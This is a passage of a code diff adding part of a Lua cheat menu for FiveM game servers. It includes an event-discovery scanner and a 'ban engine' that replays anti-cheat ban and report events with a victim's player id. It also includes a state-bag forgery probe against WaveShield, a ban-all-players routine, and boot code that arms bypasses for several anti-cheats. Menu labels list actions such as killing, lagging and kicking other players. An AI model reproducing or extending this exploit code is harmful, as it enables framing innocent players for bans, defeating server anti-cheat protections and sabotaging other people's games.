+    purgeLegacyCategories()
+end
+
+-- ---------------------------------------------------------------------------
+-- AUDIT (DISCOVERY)
+--
+-- The ban engine can only replay an event the server already accepts. This
+-- module discovers those events without guessing: it records every outbound
+-- TriggerServerEvent frame this client sends, and it statically reads the
+-- started resources' client files for TriggerServerEvent("name", ...) call
+-- sites. Both surfaces are passive: no event is emitted and no native is
+-- hooked. The outbound recorder runs inside Susano's event callback, so it is
+-- string-only and native-free by construction; a native call there re-enters
+-- the native layer and freezes the menu.
+--
+-- The scan is the only part that touches the filesystem. It runs on an
+-- explicit row press in a worker thread with a time budget. A resource whose
+-- client files are not downloadable yields paths but no contents; the scan
+-- reports that as zero files read, never as an error.
+-- ---------------------------------------------------------------------------
+Menu.__vgdAudit = (function()
+    local A = {
+        enabled = true,
+        paused = false,
+        scanning = false,
+        seq = 0,
+        names = {},
+        nameCount = 0,
+        candidates = {},
+        candidateCount = 0,
+        scannedResources = 0,
+        readFiles = 0,
+        lastScan = 0,
+        lastScanMs = 0,
+        maxNames = 1024,
+        maxFileBytes = 262144,
+        maxFilesPerResource = 96,
+        maxResources = 256,
+        maxScanMs = 8000,
+        maxCandidates = 512,
+        -- Block trace. The outbound recorder owns the full frame list; this
+        -- side records only the frames a shield actually dropped, plus the
+        -- replicated state-bag keys the native hook refused. The reason and
+        -- sequence number are enough to correlate a kick with the last block
+        -- without logging payloads or calling a native in the event bridge.
+        blocked = {},
+        blockedCount = 0,
+        lastBlocked = nil,
+        stateBags = {},
+        stateBagCount = 0,
+        lastStateBag = nil,
+        trace = false,
+        maxBlocked = 256,
+    }
+
+    local STRONG = { "ban", "kick", "punish", "detain", "jail", "blacklist" }
+    local MEDIUM = { "report", "flag", "detect", "violation", "cheat", "hack", "anticheat", "security", "integrity", "admin", "ac_", "_ac" }
+    local SAFE = { "unban", "banlist", "ban_list", "banned", "bancheck", "ban_check", "banappeal", "ban_appeal", "kickstart", "kick_veh", "bank" }
+
+    local function scoreName(name)
+        local low = string.lower(name)
+        for i = 1, #SAFE do
+            if string.find(low, SAFE[i], 1, true) then return -50 end
+        end
+        local score = 0
+        for i = 1, #STRONG do
+            if string.find(low, STRONG[i], 1, true) then score = score + 10 end
+        end
+        for i = 1, #MEDIUM do
+            if string.find(low, MEDIUM[i], 1, true) then score = score + 3 end
+        end
+        if string.find(low, "waveshield", 1, true) then score = score - 40 end
+        return score
+    end
+
+    function A.score(name)
+        return scoreName(name)
+    end
+
+    function A.record(name, payload)
+        if not A.enabled or A.paused then return end
+        if type(name) ~= "string" or name == "" then return end
+        A.seq = A.seq + 1
+        local rec = A.names[name]
+        if not rec then
+            if A.nameCount >= A.maxNames then return end
+            rec = { count = 0, first = A.seq, last = 0, score = scoreName(name), bytes = 0 }
+            A.names[name] = rec
+            A.nameCount = A.nameCount + 1
+        end
+        rec.count = rec.count + 1
+        rec.last = A.seq
+        if type(payload) == "string" then rec.bytes = #payload end
+    end
+
+    function A.setTrace(state)
+        A.trace = state == true
+        return A.trace
+    end
+
+    -- reason: "seed" (Guardian report name), "ac" (generic AC pattern),
+    -- "ws" (WaveShield payload choke) or "statebag" (replicated key drop).
+    function A.block(name, reason)
+        if type(name) ~= "string" or name == "" then return end
+        local rec = A.blocked[name]
+        if not rec then
+            if A.blockedCount >= A.maxBlocked then return end
+            rec = { count = 0, first = A.seq, reason = reason or "" }
+            A.blocked[name] = rec
+            A.blockedCount = A.blockedCount + 1
+        end
+        rec.count = rec.count + 1
+        rec.last = A.seq
+        rec.reason = reason or rec.reason
+        A.lastBlocked = { name = name, reason = rec.reason, at = A.seq }
+        if A.trace and not rec.traced then
+            rec.traced = true
+            print(("[VGD] blocked %-40s %s"):format(name, rec.reason))
+        end
+    end
+
+    function A.statebag(key)
+        if type(key) ~= "string" or key == "" then return end
+        local rec = A.stateBags[key]
+        if not rec then
+            if A.stateBagCount >= A.maxBlocked then return end
+            rec = { count = 0, first = A.seq }
+            A.stateBags[key] = rec
+            A.stateBagCount = A.stateBagCount + 1
+        end
+        rec.count = rec.count + 1
+        rec.last = A.seq
+        A.lastStateBag = key
+        if A.trace and not rec.traced then
+            rec.traced = true
+            print(("[VGD] blocked statebag %s"):format(key))
+        end
+    end
+
+    local function addCandidate(name, resource, file)
+        if type(name) ~= "string" or name == "" or #name > 160 then return end
+        local score = scoreName(name)
+        if score < 3 then return end
+        local rec = A.candidates[name]
+        if rec then
+            if score > rec.score then rec.score = score end
+            return
+        end
+        if A.candidateCount >= A.maxCandidates then return end
+        A.candidates[name] = { score = score, resource = resource or "", file = file or "" }
+        A.candidateCount = A.candidateCount + 1
+    end
+
+    local function scanCode(code, resource, path)
+        for name in code:gmatch("TriggerServerEvent%s*%(%s*[\"']([^\"']+)[\"']") do
+            addCandidate(name, resource, path)
+        end
+        for name in code:gmatch("TriggerServerEventInternal%s*%(%s*[\"']([^\"']+)[\"']") do
+            addCandidate(name, resource, path)
+        end
+        for name in code:gmatch("TriggerServerEvent%s*%(%s*%[%[([^%]]+)%]%]") do
+            addCandidate(name, resource, path)
+        end
+    end
+
+    local function resourceFiles(resource)
+        if type(Susano) == "table" and type(Susano.GetResourceFiles) == "function" then
+            local ok, list = pcall(Susano.GetResourceFiles, resource)
+            if ok and type(list) == "table" and #list > 0 then return list end
+        end
+        local files = {}
+        if type(LoadResourceFile) ~= "function" then return files end
+        local manifest = nil
+        local ok, content = pcall(LoadResourceFile, resource, "fxmanifest.lua")
+        if ok and type(content) == "string" then manifest = content end
+        if not manifest then
+            ok, content = pcall(LoadResourceFile, resource, "__resource.lua")
+            if ok and type(content) == "string" then manifest = content end
+        end
+        if not manifest then return files end
+        for path in manifest:gmatch("[\"']([^\"']+%.lua)[\"']") do
+            files[#files + 1] = path
+        end
+        return files
+    end
+
+    local function scanResource(resource)
+        local files = resourceFiles(resource)
+        local read = 0
+        for i = 1, #files do
+            if read >= A.maxFilesPerResource then break end
+            local path = files[i]
+            if type(path) == "string" and #path > 4 and string.sub(path, -4) == ".lua" then
+                local ok, code = pcall(LoadResourceFile, resource, path)
+                if ok and type(code) == "string" and #code > 0 and #code <= A.maxFileBytes then
+                    read = read + 1
+                    A.readFiles = A.readFiles + 1
+                    scanCode(code, resource, path)
+                    if read % 16 == 0 then Citizen.Wait(0) end
+                end
+            end
+        end
+        return read
+    end
+
+    function A.scan()
+        if A.scanning then return false, "scan already running" end
+        A.scanning = true
+        local start = GetGameTimer()
+        local resources = 0
+        local total = 0
+        if type(GetNumResources) == "function" then
+            local ok, n = pcall(GetNumResources)
+            if ok and type(n) == "number" then total = n end
+        end
+        for i = 0, math.min(total, A.maxResources) - 1 do
+            if GetGameTimer() - start > A.maxScanMs then break end
+            local ok, resource = pcall(GetResourceByFindIndex, i)
+            if ok and type(resource) == "string" and resource ~= "" then
+                local okState, state = pcall(GetResourceState, resource)
+                if okState and state == "started" then
+                    resources = resources + 1
+                    scanResource(resource)
+                    if resources % 8 == 0 then Citizen.Wait(0) end
+                end
+            end
+        end
+        A.scannedResources = resources
+        A.lastScan = GetGameTimer()
+        A.lastScanMs = A.lastScan - start
+        A.scanning = false
+        return true, ("%d resource(s), %d file(s), %d candidate(s), %d ms"):format(
+            resources, A.readFiles, A.candidateCount, A.lastScanMs)
+    end
+
+    local function sorted(map)
+        local list = {}
+        for key, rec in pairs(map) do list[#list + 1] = { key = key, rec = rec } end
+        table.sort(list, function(a, b)
+            local sa = (a.rec.score or 0) * 100000 + (a.rec.count or 0)
+            local sb = (b.rec.score or 0) * 100000 + (b.rec.count or 0)
+            if sa ~= sb then return sa > sb end
+            return a.key < b.key
+        end)
+        return list
+    end
+
+    function A.dump()
+        O.log("audit: %d outbound name(s), %d candidate(s), %d resource(s), %d file(s)",
+            A.nameCount, A.candidateCount, A.scannedResources, A.readFiles)
+        local out = sorted(A.names)
+        for i = 1, math.min(#out, 24) do
+            local e = out[i]
+            O.log("  out  %-44s score %-3d count %-4d bytes %d",
+                e.key, e.rec.score or 0, e.rec.count or 0, e.rec.bytes or 0)
+        end
+        local cand = sorted(A.candidates)
+        for i = 1, math.min(#cand, 24) do
+            local e = cand[i]
+            O.log("  cand %-44s score %-3d %s / %s",
+                e.key, e.rec.score or 0, e.rec.resource or "", e.rec.file or "")
+        end
+
+        if A.blockedCount > 0 or A.stateBagCount > 0 then
+            O.log("  blocked %d name(s), %d statebag key(s)",
+                A.blockedCount, A.stateBagCount)
+            local bl = {}
+            for key, rec in pairs(A.blocked) do bl[#bl + 1] = { key = key, rec = rec } end
+            table.sort(bl, function(a, b) return (a.rec.count or 0) > (b.rec.count or 0) end)
+            for i = 1, math.min(#bl, 16) do
+                O.log("  block %-40s %-10s count %d", bl[i].key,
+                    bl[i].rec.reason or "", bl[i].rec.count or 0)
+            end
+            if A.lastBlocked then
+                O.log("  last block %s (%s)", A.lastBlocked.name,
+                    A.lastBlocked.reason or "")
+            end
+            local sb = {}
+            for key, rec in pairs(A.stateBags) do sb[#sb + 1] = { key = key, rec = rec } end
+            table.sort(sb, function(a, b) return (a.rec.count or 0) > (b.rec.count or 0) end)
+            for i = 1, math.min(#sb, 16) do
+                O.log("  bag   %-40s count %d", sb[i].key, sb[i].rec.count or 0)
+            end
+        end
+        return true
+    end
+
+    function A.clear(keepNames)
+        if not keepNames then
+            A.names = {}
+            A.nameCount = 0
+            -- The block trace is the kick-correlation record; a scan keeps
+            -- it. Only a full clear (operator reset) drops it.
+            A.blocked = {}
+            A.blockedCount = 0
+            A.lastBlocked = nil
+            A.stateBags = {}
+            A.stateBagCount = 0
+            A.lastStateBag = nil
+        end
+        A.candidates = {}
+        A.candidateCount = 0
+        A.scannedResources = 0
+        A.readFiles = 0
+        A.lastScan = 0
+        A.lastScanMs = 0
+        return true
+    end
+
+    return A
+end)()
+
+-- ---------------------------------------------------------------------------
+-- BAN ENGINE
+--
+-- A ban is an authority decision made by the server. The client cannot make
+-- the server ban someone it does not want to ban; it can only send an event
+-- the server already accepts. Every AC that bans a payload id instead of the
+-- event source is a vector. Every AC that binds the ban to the sender is not.
+--
+-- WaveShield v4 and v15.1 bind the ban to the event source and to the state
+-- bag owner: BanEventHandler(source, data) uses the event source, and the
+-- server's player state bag is registered with the client's slot as owning
+-- peer, so a write to player:<victim> is dropped before the handler runs.
+-- The WaveShield probe below is therefore a legacy-build check only. It names
+-- the victim's bag, never our own, so a build without the ownership check
+-- bans the victim and a modern build drops the packet; it cannot self-ban.
+--
+-- No event name is hard-coded. A server whose AC is not discovered by the
+-- audit produces zero candidates and a one-line diagnosis, never a spray.
+-- ---------------------------------------------------------------------------
+Menu.__vgdBan = (function(AUDIT)
+    local B = {
+        cooldown = 2500,
+        last = -100000,
+        bulk = false,
+        delay = 150,
+        maxCandidates = 8,
+        maxShapes = 4,
+        reason = "Cheat Detected",
+        lastReport = nil,
+    }
+
+    local STRONG = { "ban", "kick", "punish" }
+    local REPORT_NAMES = { "report", "flag", "detect", "violation", "cheat", "hack" }
+
+    local function isWsName(name)
+        local set = Menu.__vgd_wsBanNames
+        if type(set) == "table" and set[name] then return true end
+        if type(name) == "string" and string.find(string.lower(name), "waveshield", 1, true) then return true end
+        return false
+    end
+
+    local function kindOf(name)
+        if type(name) ~= "string" then return nil end
+        local low = string.lower(name)
+        for i = 1, #STRONG do
+            if string.find(low, STRONG[i], 1, true) then return "ban" end
+        end
+        for i = 1, #REPORT_NAMES do
+            if string.find(low, REPORT_NAMES[i], 1, true) then return "report" end
+        end
+        return nil
+    end
+
+    -- A report event on a guard that binds the ban to the event source is a
+    -- self-ban, not a vector. The guard scan already names the known vendors;
+    -- an unknown resource is still allowed, because the 069-class ACs publish
+    -- no vendor metadata and their report event is the actual payload vector.
+    local function knownSelfBinding(resource)
+        if type(resource) ~= "string" or resource == "" then return false end
+        local acs = (type(S) == "table") and S.acs or nil
+        if type(acs) ~= "table" then return false end
+        for i = 1, #acs do
+            local ac = acs[i]
+            if ac.resource == resource and ac.vendor ~= "unknown" then
+                return true
+            end
+        end
+        return false
+    end
+
+    local function sendEvent(name, args)
+        local send = rawget(_G, "TriggerServerEventInternal")
+        local plain = rawget(_G, "TriggerServerEvent")
+        local mp = rawget(_G, "msgpack")
+        local cmp = rawget(_G, "cmsgpack")
+        local delivered = false
+        if type(send) == "function" then
+            local ok, packed
+            if type(mp) == "table" and type(mp.pack_args) == "function" then
+                ok, packed = pcall(mp.pack_args, table.unpack(args))
+            elseif type(mp) == "table" and type(mp.pack) == "function" then
+                ok, packed = pcall(mp.pack, args)
+            elseif type(cmp) == "table" and type(cmp.pack) == "function" then
+                ok, packed = pcall(cmp.pack, args)
+            end
+            if ok and type(packed) == "string" then
+                delivered = pcall(send, name, packed, #packed) or delivered
+            end
+        end
+        if type(plain) == "function" then
+            delivered = pcall(plain, name, table.unpack(args)) or delivered
+        end
+        return delivered
+    end
+
+    local function shapesFor(id)
+        local r = B.reason
+        return {
+            { id },
+            { id, r },
+            { r, id },
+            { id, r, 0 },
+            { { playerId = id, reason = r } },
+            { { id = id, reason = r } },
+            { { target = id, reason = r } },
+            { { source = id, reason = r } },
+            { { src = id, reason = r } },
+            { { player = id, reason = r } },
+        }
+    end
+
+    local function reportShapesFor(id)
+        local r = B.reason
+        return {
+            { id, r },
+            { id },
+            { { targetId = id, reason = r } },
+            { { playerId = id, reason = r } },
+        }
+    end
+
+    local function candidates(force)
+        local list = {}
+        local seen = {}
+        local function add(name, score, source, outbound)
+            if type(name) ~= "string" or name == "" or seen[name] then return end
+            if isWsName(name) then return end
+            local kind = kindOf(name)
+            if not kind then return end
+            if kind == "report" then
+                if outbound and not force then return end
+                if not outbound and not force and knownSelfBinding(source) then return end
+            end
+            seen[name] = true
+            list[#list + 1] = {
+                name = name,
+                score = score or 0,
+                source = source or "",
+                kind = kind,
+            }
+        end
+        for name, rec in pairs(AUDIT.candidates) do
+            add(name, rec.score, rec.resource, false)
+        end
+        for name, rec in pairs(AUDIT.names) do
+            local score = rec.score or 0
+            if score >= 10 then
+                add(name, score, "outbound", true)
+            elseif force and score >= 3 then
+                add(name, score, "outbound", true)
+            end
+        end
+        table.sort(list, function(a, b)
+            if a.kind ~= b.kind then return a.kind == "ban" end
+            if a.score ~= b.score then return a.score > b.score end
+            return a.name < b.name
+        end)
+        return list
+    end
+
+    local function dispatch(targetId, force)
+        local list = candidates(force)
+        if #list == 0 then return 0, 0 end
+        local sent = 0
+        AUDIT.paused = true
+        for i = 1, math.min(#list, B.maxCandidates) do
+            local cand = list[i]
+            local shapes = (cand.kind == "ban") and shapesFor(targetId) or reportShapesFor(targetId)
+            for s = 1, math.min(#shapes, B.maxShapes) do
+                sendEvent(cand.name, shapes[s])
+                sent = sent + 1
+                Citizen.Wait(B.delay)
+            end
+        end
+        AUDIT.paused = false
+        return sent, #list
+    end
+
+    local function wsProbe(targetId)
+        local set = rawget(_G, "SetStateBagValue")
+        local mp = rawget(_G, "msgpack")
+        local cmp = rawget(_G, "cmsgpack")
+        local pack = nil
+        if type(mp) == "table" and type(mp.pack) == "function" then
+            pack = mp.pack
+        elseif type(cmp) == "table" and type(cmp.pack) == "function" then
+            pack = cmp.pack
+        end
+        if type(set) ~= "function" or not pack then
+            return false, "no state-bag primitive"
+        end
+        local names = Menu.__vgd_wsBanNames
+        if type(names) ~= "table" then return false, "no WaveShield token" end
+        local bag = ("player:%d"):format(targetId)
+        local okPack, packed = pcall(pack, { "Cheat Detected", {}, 0, 0 })
+        if not okPack or type(packed) ~= "string" then return false, "pack failed" end
+        local tried = 0
+        for token in pairs(names) do
+            if type(token) == "string" and token ~= "" then
+                local ok, accepted = pcall(set, bag, token, packed, #packed, true)
+                tried = tried + 1
+                if ok and accepted == true then
+                    return true, ("accepted locally (%d token(s))"):format(tried)
+                end
+                if tried >= 4 then break end
+            end
+        end
+        return false, ("rejected locally (%d token(s))"):format(tried)
+    end
+
+    function B.banPlayer(targetId, force)
+        targetId = tonumber(targetId)
+        if not targetId then return false, "no target selected" end
+        local okSelf, selfId = pcall(GetPlayerServerId, PlayerId())
+        if okSelf and targetId == selfId then return false, "target is self" end
+        local now = GetGameTimer()
+        if not B.bulk and now - B.last < B.cooldown then
+            return false, ("cooldown %d ms"):format(B.cooldown - (now - B.last))
+        end
+        B.last = now
+        Citizen.CreateThread(function()
+            local sent, cands = dispatch(targetId, force)
+            local wsOk, wsWhy = wsProbe(targetId)
+            B.lastReport = {
+                target = targetId,
+                sent = sent,
+                candidates = cands,
+                ws = wsWhy,
+                at = GetGameTimer(),
+            }
+            O.log("ban: target %d | %d event(s) / %d candidate(s) | statebag %s",
+                targetId, sent, cands, wsWhy)
+            if sent == 0 and not wsOk then
+                O.log("ban: no vector found. open Audit > Events, run Scan, then retry")
+            end
+        end)
+        return true
+    end
+
+    function B.banAll()
+        if B.bulk then return false, "ban all already running" end
+        local okSelf, selfId = pcall(GetPlayerServerId, PlayerId())
+        local targets = {}
+        for _, player in ipairs(GetActivePlayers()) do
+            local ok, id = pcall(GetPlayerServerId, player)
+            if ok and type(id) == "number" and (not okSelf or id ~= selfId) then
+                targets[#targets + 1] = id
+            end
+        end
+        if #targets == 0 then return false, "no other players" end
+        B.bulk = true
+        Citizen.CreateThread(function()
+            O.log("ban: all -> %d target(s)", #targets)
+            for i = 1, #targets do
+                local sent = dispatch(targets[i])
+                local wsOk, wsWhy = wsProbe(targets[i])
+                O.log("ban: %d/%d target %d -> %d event(s), statebag %s",
+                    i, #targets, targets[i], sent, wsWhy)
+                Citizen.Wait(500)
+            end
+            B.bulk = false
+            O.log("ban: all done")
+        end)
+        return true, #targets
+    end
+
+    function B.report()
+        local r = B.lastReport
+        if r then
+            O.log("ban: last target %d | %d event(s) / %d candidate(s) | statebag %s",
+                r.target, r.sent, r.candidates, r.ws)
+        else
+            O.log("ban: no report yet")
+        end
+        local list = candidates(true)
+        O.log("ban: %d candidate event(s)", #list)
+        for i = 1, math.min(#list, 16) do
+            O.log("  %-44s %-6s score %-3d %s",
+                list[i].name, list[i].kind, list[i].score, list[i].source)
+        end
+        return true
+    end
+
+    return B
+end)(Menu.__vgdAudit)
+
+Menu.__vgd_banPlayer = function(targetId, force)
+    local B = Menu.__vgdBan
+    if type(B) ~= "table" then return false, "engine not installed" end
+    return B.banPlayer(targetId or Menu.SelectedPlayer, force)
+end
+
+-- ---------------------------------------------------------------------------
+-- BAN ROWS
+--
+-- The Destroyer tab no longer carries the audit scan, the mass action or the
+-- forced-candidate row. They are swept on every load so a stale copy from a
+-- previous execution cannot survive a reload; the engines stay installed for
+-- Online > Troll > Ban Player, which remains a single-target action.
+--
+-- Online > Troll > Ban Player becomes a real action. The old toggle ran a
+-- local attach thread that never produced a ban and has been retired. The
+-- sweep is idempotent, so a reload cannot append a second block.
+-- ---------------------------------------------------------------------------
+Menu.__vgdInstallBan = function()
+    if type(Menu) ~= "table" or type(Menu.Categories) ~= "table" then return false end
+    if type(Menu.__vgdBan) ~= "table" or type(Menu.__vgdAudit) ~= "table" then
+        return false
+    end
+
+    local banRow = findItem("Online", "Troll", "Ban Player")
+    if banRow then
+        banRow.type = "action"
+        banRow.value = nil
+        banRow.risk = true
+        banRow.onClick = function()
+            local ok, result, why = pcall(Menu.__vgd_banPlayer)
+            if not ok then
+                O.log("ban: %s", tostring(result))
+            elseif not result then
+                O.log("ban: %s", tostring(why))
+            end
+        end
+    end
+
+    local tab = collapseExploitTab()
+    if not tab then return false end
+    tab.items = tab.items or {}
+    for i = #tab.items, 1, -1 do
+        local item = tab.items[i]
+        if item.name == "Scan + Dump" or item.name == "Ban All Players"
+            or item.name == "Send Top Candidate" or item.name == "Ban Diagnostics"
+            or (item.isSeparator and item.separatorText == "Ban") then
+            table.remove(tab.items, i)
+        end
+    end
+
+    return true
+end
+
+-- ---------------------------------------------------------------------------
+-- ONLINE > TROLL WARNING MARKERS
+-- ---------------------------------------------------------------------------
+-- Only the rows whose primary effect is to harm, kill, restrain, remove or
+-- sabotage the selected player, their vehicle or the server carry the warning
+-- marker: shoot, taze, flash, explode and their loops, kill, launch, bug,
+-- ragdoll, cage, lag, hitmen, ban and the vehicle-destruction rows. The joke
+-- rows, emotes, attach toys, visual/audio spam, movement helpers, utility
+-- reads and the config selectors stay clean on purpose. The list is explicit,
+-- so a row is marked only when it is named here; the patched library renders
+-- the red warning triangle for item.risk. Runs once per build, after the base
+-- rows, the Flash rows and the Lumia merge are all in place.
+Menu.__vgdTagTrollRisk = function()
+    if type(Menu) ~= "table" or type(Menu.Categories) ~= "table" then return false end
+    local online = nil
+    for _, category in ipairs(Menu.Categories) do
+        if type(category) == "table" and category.name == "Online" then
+            online = category
+            break
+        end
+    end
+    local troll = nil
+    for _, tab in ipairs((online and online.tabs) or {}) do
+        if type(tab) == "table" and tab.name == "Troll" then
+            troll = tab
+            break
+        end
+    end
+    if not troll or type(troll.items) ~= "table" then return false end
+
+    local harmful = {
+        ["Flash Method"] = true,
+        ["Flash Loop"] = true,
+        ["Ban Player"] = true,
+        ["Shoot Selected"] = true,
+        ["Taze Selected"] = true,
+        ["Taze Loop"] = true,
+        ["Explode Selected"] = true,
+        ["Explosion Loop"] = true,
+        ["Ragdoll Selected"] = true,
+        ["Cage Selected"] = true,
+        ["Launch Selected"] = true,
+        ["Bug Selected"] = true,
+        ["Hitman Loop"] = true,
+        ["Lag Selected"] = true,
+        ["Mass Cage"] = true,
+        ["Send Hit"] = true,
+        ["Black Hole On Player"] = true,
+        ["Force Fall"] = true,
+        ["Spawn Ped Attack"] = true,
+        ["Stuck Player"] = true,
+        ["Glitch Player"] = true,
+        ["Burn Player"] = true,
+        ["Vehicle Rain"] = true,
+        ["Ram Player"] = true,
+        ["Crush Player"] = true,
+        ["Asteroid Attack"] = true,
+        ["Explode Heli On Player"] = true,
+        ["Kill Player"] = true,
+        ["Kick Player [AtlanticRP]"] = true,
+        ["Send Vehicle to Ocean"] = true,
+        ["Kick Player From Vehicle"] = true,
+        ["Delete Player Vehicle"] = true,
+        ["Break Wheels"] = true,
+        ["Burst All Tires"] = true,
+        ["Launch Player Vehicle"] = true,
+        ["Explode Player Vehicle"] = true,
+        ["Babayaga"] = true,
+    }
+
+    for i = 1, #troll.items do
+        local item = troll.items[i]
+        if type(item) == "table" then
+            item.risk = harmful[item.name] or nil
+        end
+    end
+    return true
+end
+
+-- ---------------------------------------------------------------------------
+-- BUILD
+-- ---------------------------------------------------------------------------
+local function build()
+    if type(Menu) ~= "table" or type(Menu.Categories) ~= "table" then
+        return false
+    end
+
+    removeLegacyEntries()
+    installBypassProfiles()
+    installBlockedEvents()
+    installSeed()
+    installMovement()
+    installVoice()
+    installLockPlayer()
+    installUncuff()
+    installCombatUnlock()
+    installSettingsDefaults()
+    installProtection()
+    installCrasher()
+    installServerActions()
+    Menu.__vgdInstallBan()
+    installSink()
+    installFlash()
+    installExplodeVehicle()
+    installFightParty()
+    installVehicleSpoof()
+    installRampFix()
+    installLumiaFeatures()
+    Menu.__vgdInstallSearch()
+    reorderMainCategories()
+    reorderPlayerTabs()
+    reorderExploitTabs()
+    Menu.__vgdStartTargetWatch()
+
+    -- Re-check after the new categories are installed. This catches a stale
+    -- category that was appended while the old menu table was still alive.
+    purgeLegacyCategories()
+
+    -- Enforce the operator-facing Lumia surface after every installer and the
+    -- legacy purge: one "Lumia" page, no Visual tab, Online rows mirrored.
+    if type(Menu.__vgdEnforceLumiaSurface) == "function" then
+        Menu.__vgdEnforceLumiaSurface()
+    end
+
+    -- The Troll markers land after the Lumia merge and the legacy purge, so a
+    -- row mounted by any installer is covered exactly once.
+    if type(Menu.__vgdTagTrollRisk) == "function" then
+        Menu.__vgdTagTrollRisk()
+    end
+
+    -- If an old script calls AddCategory after us, keep the legacy tab out.
+    if type(Menu.AddCategory) == "function" and not Menu.__vgd_category_guard then
+        local rawAddCategory = Menu.AddCategory
+        Menu.__vgd_category_guard = true
+        Menu.AddCategory = function(category, extra)
+            if isLegacyCategory(category) then return nil end
+            return rawAddCategory(category, extra)
+        end
+    end
+
+    -- Install after every other surface wrapper so the snow pass is the last
+    -- thing painted over the menu for this frame.
+    installSnowfall()
+    installSelfTargetRowFilter()
+
+    return true
+end
+
+-- ---------------------------------------------------------------------------
+-- BOOT
+-- ---------------------------------------------------------------------------
+function UI.boot()
+    O.log("build %s", MENU_REV)
+    O.thread()
+
+    -- Delete/Backspace fallback poll. 40 ms is faster than a frame at 30 FPS
+    -- and cheap enough for two GetAsyncKeyState calls. The frame-accurate
+    -- caller is the hook loader.lua injects into Menu.HandleInput; this one
+    -- keeps both close keys working if the remote library ever loses that
+    -- marker. Register it before A.boot() so a protection arm error cannot
+    -- leave the menu without its close keys.
+    O.every("menuHide", 40, Menu.__vgdDeleteTick, 0)
+
+    -- Scan before arming the firewall and installing the Bypass rows so only
+    -- real resources appear and the firewall does not trigger a second scan.
+    S.scan()
+    A.boot()
+    if type(CU) == "table" and type(CU.arm) == "function"
+        and not CU.isActive() then
+        pcall(CU.arm)
+    end
+    build()
+
+    -- CyberAC keeps its own config tables; arm the gate before the first
+    -- detector pass and re-assert it from the scheduler. The supervisor is
+    -- also the retry path when the resource starts after this loader.
+    S.cyberac.autoArm()
+    O.every("cyberac", 10000, S.cyberac.tick, 2500)
+
+    S.xeroshield.autoArm()
+    O.every("xeroshield", 500, S.xeroshield.tick, 100)
+
+    -- Delayed second pass: a stale menu instance or a late AddCategory call
+    -- cannot keep the old Vanguard category alive.
+    pcall(function()
+        Citizen.CreateThread(function()
+            Citizen.Wait(1200)
+            purgeLegacyCategories()
+        end)
+    end)
+
+    -- The menu is a Susano overlay: while it is visible, WaveShield's anti-exec
+    -- probe sees the cursor leave the centre and the gameplay camera stay
+    -- still. Arm the guard's own overlay exports as soon as the menu becomes
+    -- visible and refresh them every second. This uses the same legitimate
+    -- export path as the manual Bypass row, never a native hook, and closes the
+    -- 5 s export window so the probe cannot accumulate three strikes between
+    -- two scheduler ticks.
+    local lastShieldRefresh = 0
+    O.every("shield", 100, function()
+        -- The declarations are session state, not menu state: a feature can be
+        -- active with the overlay closed. Arm as soon as a guard is known and
+        -- refresh the 5 s windows for the whole session.
+        if not S.suppressOn
+            and (S.suppressible() > 0 or S.strictTargets() > 0) then
+            S.setSuppress(true)
+        end
+        if not S.disableOverlayProbe
+            and (S.suppressible() > 0 or S.strictTargets() > 0) then
+            S.setOverlayProbe(true)
+        end
+        if not S.suppressOn then return end
+        local now = O.now()
+        if now - lastShieldRefresh >= 1000 then
+            lastShieldRefresh = now
+            S.refresh()
+            -- Deferred declarations from native-hook callbacks flush here, on
+            -- the scheduler, never inside the hook. This keeps giveWeapon
+            -- covered even when the strict scan lands a tick after the give.
+            local bridge = Menu.__vgdDeclBridge
+            if type(Menu.__vgdDeclareFlush) == "function"
+                and type(bridge) == "table" and next(bridge.pending or {}) ~= nil then
+                Menu.__vgdDeclareFlush()
+            end
+            -- Every teleport/noclip branch reads the secured timer with a
+            -- 10 s grace. Feed the guard's own local decoder once a second;
+            -- the value is never replicated and the bag name is never
+            -- written, so the server's reserved-bag detector sees nothing.
+            if S.strictTargets() > 0
+                and type(Menu.__vgd_wsSecuredTimer) == "function" then
+                Menu.__vgd_wsSecuredTimer()
+            end
+        end
+    end, 0)
+
+    O.every("scan", 30000, function()
+        if #S.acs == 0 then S.scan() end
+    end, 4000)
+
+    -- GlobalState and the convar can arrive after the loader starts. Refresh
+    -- the exact ban-event name outside the outbound hook; log only on change.
+    O.every("wsBanToken", 30000, function()
+        if type(Menu.__vgd_wsComputeBanNames) ~= "function" then return end
+        local before = Menu.__vgd_wsBanCount or 0
+        local after = Menu.__vgd_wsComputeBanNames()
+        if after ~= before then
+            if after > 0 then
+                wsSay("choke-1 armed  mode=ban-event  names=" .. after .. "  hooks=1")
+            else
+                wsSay("choke-1 waiting  reason=ban-token-unavailable")
+            end
+        end
+    end, 7000)
+
+    O.log("build %s loaded", MENU_REV)
+end
+
+UI.boot()
+
+return UI
+
+
+end)(O,S,E,D,F,V,M,SN,C,G,FL,A,ST,SB,VS,K,L,VC,CU,UC,FA,TP,FP,SP,Menu)
+
+
+end)()
+-- <<< VANGUARD MODULE END
 
